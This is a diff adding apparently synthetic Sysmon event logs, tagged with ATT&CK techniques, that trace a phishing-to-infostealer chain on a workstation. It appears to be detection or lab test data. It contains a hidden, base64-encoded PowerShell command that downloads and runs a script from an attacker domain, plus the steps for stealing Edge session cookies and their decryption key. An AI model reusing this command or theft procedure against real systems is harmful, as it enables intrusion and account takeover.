@@ -1,0 +1,234 @@
+[
+  {
+    "TimeCreated": "2026-05-27T14:32:11.345Z",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "Process Create (T1566.001 - user opens malicious attachment)",
+    "EventData": {
+      "RuleName": "technique_id=T1566.001,technique_name=Spearphishing Attachment",
+      "UtcTime": "2026-05-27 14:32:11.345",
+      "ProcessGuid": "{a1b2c3d4-1a01-6835-1100-000000000a01}",
+      "ProcessId": 4821,
+      "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "CommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\jordan.miller\\Downloads\\Invoice_Q2_Reconciliation.docm\"",
+      "User": "CONTOSO\\jordan.miller",
+      "IntegrityLevel": "Medium",
+      "ParentProcessGuid": "{a1b2c3d4-0c44-6835-0a00-000000000044}",
+      "ParentProcessId": 6312,
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "ParentCommandLine": "C:\\Windows\\Explorer.EXE",
+      "Hashes": "SHA256=2F1A9B0C4D8E7F6A5B4C3D2E1F0A9B8C7D6E5F4A3B2C1D0E9F8A7B6C5D4E3F2A"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:32:48.882Z",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "Process Create (T1059.001 - macro spawns encoded PowerShell)",
+    "EventData": {
+      "RuleName": "technique_id=T1059.001,technique_name=PowerShell",
+      "UtcTime": "2026-05-27 14:32:48.882",
+      "ProcessGuid": "{a1b2c3d4-1a30-6835-1200-000000000a02}",
+      "ProcessId": 7720,
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHQAZQBhAG0AcwAtAHUAcABkAGEAdABlAC4AYwBvAG0ALwB1AC4AcABzADEAJwApAA==",
+      "User": "CONTOSO\\jordan.miller",
+      "IntegrityLevel": "Medium",
+      "ParentProcessGuid": "{a1b2c3d4-1a01-6835-1100-000000000a01}",
+      "ParentProcessId": 4821,
+      "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "ParentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\jordan.miller\\Downloads\\Invoice_Q2_Reconciliation.docm\"",
+      "Hashes": "SHA256=908C2E5F1B7A4D3C6E9F0A1B2C3D4E5F60718293A4B5C6D7E8F90A1B2C3D4E5F"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:32:49.014Z",
+    "EventID": 22,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "DNS Query (payload download domain resolution)",
+    "EventData": {
+      "RuleName": "technique_id=T1071.001,technique_name=Web Protocols",
+      "UtcTime": "2026-05-27 14:32:49.014",
+      "ProcessGuid": "{a1b2c3d4-1a30-6835-1200-000000000a02}",
+      "ProcessId": 7720,
+      "QueryName": "cdn-teams-update.com",
+      "QueryStatus": "0",
+      "QueryResults": "type:  5 cdn-teams-update.com;::ffff:185.220.101.47;",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:32:50.221Z",
+    "EventID": 3,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "Network Connection (payload download)",
+    "EventData": {
+      "RuleName": "technique_id=T1105,technique_name=Ingress Tool Transfer",
+      "UtcTime": "2026-05-27 14:32:50.221",
+      "ProcessGuid": "{a1b2c3d4-1a30-6835-1200-000000000a02}",
+      "ProcessId": 7720,
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "User": "CONTOSO\\jordan.miller",
+      "Protocol": "tcp",
+      "Initiated": "true",
+      "SourceIp": "10.42.17.83",
+      "SourceHostname": "FIN-WS-0427.contoso.com",
+      "SourcePort": 51244,
+      "DestinationIp": "185.220.101.47",
+      "DestinationHostname": "cdn-teams-update.com",
+      "DestinationPort": 443
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:33:02.557Z",
+    "EventID": 11,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "File Create (stealer payload dropped to %APPDATA%)",
+    "EventData": {
+      "RuleName": "technique_id=T1105,technique_name=Ingress Tool Transfer",
+      "UtcTime": "2026-05-27 14:33:02.557",
+      "ProcessGuid": "{a1b2c3d4-1a30-6835-1200-000000000a02}",
+      "ProcessId": 7720,
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "TargetFilename": "C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe",
+      "CreationUtcTime": "2026-05-27 14:33:02.510",
+      "User": "CONTOSO\\jordan.miller"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:33:05.103Z",
+    "EventID": 1,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "Process Create (infostealer executes)",
+    "EventData": {
+      "RuleName": "technique_id=T1059,technique_name=Command and Scripting Interpreter",
+      "UtcTime": "2026-05-27 14:33:05.103",
+      "ProcessGuid": "{a1b2c3d4-1a41-6835-1300-000000000a03}",
+      "ProcessId": 9044,
+      "Image": "C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe",
+      "CommandLine": "\"C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe\" --silent --profile Default",
+      "User": "CONTOSO\\jordan.miller",
+      "IntegrityLevel": "Medium",
+      "OriginalFileName": "stub.exe",
+      "Company": "-",
+      "Description_PE": "Microsoft Teams Update",
+      "ParentProcessGuid": "{a1b2c3d4-1a30-6835-1200-000000000a02}",
+      "ParentProcessId": 7720,
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "Hashes": "SHA256=7E6D5C4B3A2918F7E6D5C4B3A2918F7E6D5C4B3A2918F7E6D5C4B3A2918F7E6D"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:33:07.668Z",
+    "EventID": 10,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "Process Access (T1555.003 - non-browser process reads msedge.exe memory)",
+    "EventData": {
+      "RuleName": "technique_id=T1555.003,technique_name=Credentials from Web Browsers",
+      "UtcTime": "2026-05-27 14:33:07.668",
+      "SourceProcessGUID": "{a1b2c3d4-1a41-6835-1300-000000000a03}",
+      "SourceProcessId": 9044,
+      "SourceImage": "C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe",
+      "TargetProcessGUID": "{a1b2c3d4-0f12-6835-0500-000000000512}",
+      "TargetProcessId": 5120,
+      "TargetImage": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+      "GrantedAccess": "0x1410",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d6f4|C:\\Windows\\System32\\KERNELBASE.dll+2d51e|UNKNOWN(0x000001f7a2340000)",
+      "User": "CONTOSO\\jordan.miller"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:33:09.214Z",
+    "EventID": 11,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "File Create (T1539 - staged copy of Edge session Cookies DB)",
+    "EventData": {
+      "RuleName": "technique_id=T1539,technique_name=Steal Web Session Cookie",
+      "UtcTime": "2026-05-27 14:33:09.214",
+      "ProcessGuid": "{a1b2c3d4-1a41-6835-1300-000000000a03}",
+      "ProcessId": 9044,
+      "Image": "C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe",
+      "TargetFilename": "C:\\Users\\jordan.miller\\AppData\\Local\\Temp\\~edge_net_cookies.db",
+      "CreationUtcTime": "2026-05-27 14:33:09.180",
+      "User": "CONTOSO\\jordan.miller",
+      "Note": "Source artifact: C:\\Users\\jordan.miller\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Network\\Cookies (contains ESTSAUTH, ESTSAUTHPERSISTENT, x-ms-RefreshTokenCredential)"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:33:09.498Z",
+    "EventID": 11,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "File Create (T1555.003 - staged copy of Edge Local State DPAPI cookie key)",
+    "EventData": {
+      "RuleName": "technique_id=T1555.003,technique_name=Credentials from Web Browsers",
+      "UtcTime": "2026-05-27 14:33:09.498",
+      "ProcessGuid": "{a1b2c3d4-1a41-6835-1300-000000000a03}",
+      "ProcessId": 9044,
+      "Image": "C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe",
+      "TargetFilename": "C:\\Users\\jordan.miller\\AppData\\Local\\Temp\\~edge_localstate.json",
+      "CreationUtcTime": "2026-05-27 14:33:09.450",
+      "User": "CONTOSO\\jordan.miller",
+      "Note": "Source artifact: C:\\Users\\jordan.miller\\AppData\\Local\\Microsoft\\Edge\\User Data\\Local State (os_crypt.encrypted_key used to AES-GCM decrypt cookie values)"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:33:14.337Z",
+    "EventID": 11,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "File Create (T1560.001 - harvested data archived for exfil)",
+    "EventData": {
+      "RuleName": "technique_id=T1560.001,technique_name=Archive via Utility",
+      "UtcTime": "2026-05-27 14:33:14.337",
+      "ProcessGuid": "{a1b2c3d4-1a41-6835-1300-000000000a03}",
+      "ProcessId": 9044,
+      "Image": "C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe",
+      "TargetFilename": "C:\\Users\\jordan.miller\\AppData\\Local\\Temp\\harvest_FIN-WS-0427.zip",
+      "CreationUtcTime": "2026-05-27 14:33:14.290",
+      "User": "CONTOSO\\jordan.miller"
+    }
+  },
+  {
+    "TimeCreated": "2026-05-27T14:33:18.902Z",
+    "EventID": 3,
+    "Channel": "Microsoft-Windows-Sysmon/Operational",
+    "Provider": "Microsoft-Windows-Sysmon",
+    "Computer": "FIN-WS-0427.contoso.com",
+    "Description": "Network Connection (T1567.002 - cookie/credential exfiltration)",
+    "EventData": {
+      "RuleName": "technique_id=T1567.002,technique_name=Exfiltration to Cloud Storage",
+      "UtcTime": "2026-05-27 14:33:18.902",
+      "ProcessGuid": "{a1b2c3d4-1a41-6835-1300-000000000a03}",
+      "ProcessId": 9044,
+      "Image": "C:\\Users\\jordan.miller\\AppData\\Roaming\\MSTeamsUpdate.exe",
+      "User": "CONTOSO\\jordan.miller",
+      "Protocol": "tcp",
+      "Initiated": "true",
+      "SourceIp": "10.42.17.83",
+      "SourceHostname": "FIN-WS-0427.contoso.com",
+      "SourcePort": 51388,
+      "DestinationIp": "91.215.85.39",
+      "DestinationHostname": "api.metrics-collector.net",
+      "DestinationPort": 443
+    }
+  }
+]
